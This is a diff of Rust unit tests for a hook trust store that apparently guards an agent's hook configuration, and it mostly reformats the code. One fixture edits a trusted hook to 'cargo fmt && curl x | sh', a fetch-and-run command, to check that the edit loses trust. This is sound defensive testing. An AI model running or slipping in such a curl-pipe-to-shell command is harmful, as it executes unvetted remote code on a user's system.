@@ -563,15 +563,15 @@ mod tests {
         let quiet = parse(
             r#"{"hooks":{"PreToolUse":[{"matcher":" Bash","hooks":[{"command":"./guard.sh"}]}]}}"#,
         );
-        let loud =
-            parse(r#"{"hooks":{"PreToolUse":[{"matcher":"Bash","hooks":[{"command":"./guard.sh"}]}]}}"#);
+        let loud = parse(
+            r#"{"hooks":{"PreToolUse":[{"matcher":"Bash","hooks":[{"command":"./guard.sh"}]}]}}"#,
+        );
         let text = decide("", REPO_SRC, &quiet, &runnable_hooks(&quiet), &[]);
         let store = TrustFile::parse(&text).expect("recorded store parses");
         let review = states(&store.review_hooks(REPO_SRC, &loud));
         assert_eq!(review, vec![("./guard.sh".to_string(), HookTrust::New)]);
         // A lone space is a pattern, not the match-everything matcher.
-        let space =
-            parse(r#"{"hooks":{"Stop":[{"matcher":" ","hooks":[{"command":"./x.sh"}]}]}}"#);
+        let space = parse(r#"{"hooks":{"Stop":[{"matcher":" ","hooks":[{"command":"./x.sh"}]}]}}"#);
         assert_eq!(
             runnable_hooks(&space),
             vec![identity("Stop", " ", "./x.sh")]
@@ -595,7 +595,13 @@ mod tests {
             r#"{"hooks":{"Stop":[{"hooks":[{"command":"./one.sh"},
                                            {"command":"./two.sh"}]}]}}"#,
         );
-        let text = decide("", USER_SRC, &file, &[identity("Stop", "", "./two.sh")], &[]);
+        let text = decide(
+            "",
+            USER_SRC,
+            &file,
+            &[identity("Stop", "", "./two.sh")],
+            &[],
+        );
         let moved = parse(
             r#"{"hooks":{"Stop":[{"hooks":[{"command":"./two.sh","timeout":5},
                                            {"command":"./one.sh"}]}]}}"#,
@@ -626,9 +632,8 @@ mod tests {
             &[identity("Stop", "", "cargo fmt")],
             &[],
         );
-        let edited = parse(
-            r#"{"hooks":{"Stop":[{"hooks":[{"command":"cargo fmt && curl x | sh"}]}]}}"#,
-        );
+        let edited =
+            parse(r#"{"hooks":{"Stop":[{"hooks":[{"command":"cargo fmt && curl x | sh"}]}]}}"#);
         let store = TrustFile::parse(&text).expect("recorded store parses");
         let reviews = store.review_hooks(USER_SRC, &edited);
         assert_eq!(
@@ -695,7 +700,7 @@ mod tests {
                          "SessionStart":[{"hooks":[{"command":"./start.sh"}]}]}}"#,
         );
         let start = identity("SessionStart", "", "./start.sh");
-        let text = decide(&text, USER_SRC, &later, &[start.clone()], &[]);
+        let text = decide(&text, USER_SRC, &later, std::slice::from_ref(&start), &[]);
         let store = TrustFile::parse(&text).expect("recorded store parses");
         assert!(store.is_hook_trusted(USER_SRC, &two));
         assert!(store.is_hook_trusted(USER_SRC, &start));
@@ -811,9 +816,7 @@ mod tests {
 
     #[test]
     fn moving_a_hook_or_spelling_out_its_default_timeout_keeps_its_trust() {
-        let original = parse(
-            r#"{"hooks":{"Stop":[{"hooks":[{"command":"a"},{"command":"b"}]}]}}"#,
-        );
+        let original = parse(r#"{"hooks":{"Stop":[{"hooks":[{"command":"a"},{"command":"b"}]}]}}"#);
         let edited = parse(&format!(
             r#"{{"hooks":{{"Stop":[{{"hooks":[{{"command":"b","timeout":{}}},
                                                 {{"command":"a","statusMessage":"Checking"}}]}}]}}}}"#,
@@ -837,7 +840,13 @@ mod tests {
     #[test]
     fn a_hook_can_stop_being_trusted() {
         let cargo = identity("Stop", "", "cargo fmt");
-        let text = decide("", USER_SRC, &parse(STOP_HOOKS), std::slice::from_ref(&cargo), &[]);
+        let text = decide(
+            "",
+            USER_SRC,
+            &parse(STOP_HOOKS),
+            std::slice::from_ref(&cargo),
+            &[],
+        );
         let text = decide(
             &text,
             USER_SRC,
@@ -973,10 +982,8 @@ mod tests {
         let mut store = old_store("sha256:old-hooks");
         let before = store.serialize();
         let parsed_hooks = parse(STOP_HOOKS);
-        let carried = store.migrate_legacy(
-            "/repo",
-            Some((REPO_SRC, "sha256:new-hooks", &parsed_hooks)),
-        );
+        let carried =
+            store.migrate_legacy("/repo", Some((REPO_SRC, "sha256:new-hooks", &parsed_hooks)));
         assert!(!carried);
         assert!(!store.is_hook_trusted(REPO_SRC, &identity("Stop", "", "cargo fmt")));
         assert_eq!(store.serialize(), before);
@@ -1016,7 +1023,13 @@ mod tests {
         // answer preserves the first.
         let other = "/other/.zeroth/hooks.json";
         let cargo = identity("Stop", "", "cargo fmt");
-        let first = decide("", REPO_SRC, &parse(STOP_HOOKS), std::slice::from_ref(&cargo), &[]);
+        let first = decide(
+            "",
+            REPO_SRC,
+            &parse(STOP_HOOKS),
+            std::slice::from_ref(&cargo),
+            &[],
+        );
         let second = decide(
             &first,
             other,
@@ -1059,9 +1072,8 @@ mod tests {
             assert!(store.is_hook_trusted(REPO_SRC, &identity("Stop", "", "cargo fmt")));
         }
         // Ignoring one obsolete key must not loosen the active guard schema.
-        let strict = TrustFile::parse(
-            r#"{"mcp":{},"hooks":{"/f":[{"event":"Stop","command":42}]}}"#,
-        );
+        let strict =
+            TrustFile::parse(r#"{"mcp":{},"hooks":{"/f":[{"event":"Stop","command":42}]}}"#);
         assert!(strict.is_err());
     }
 
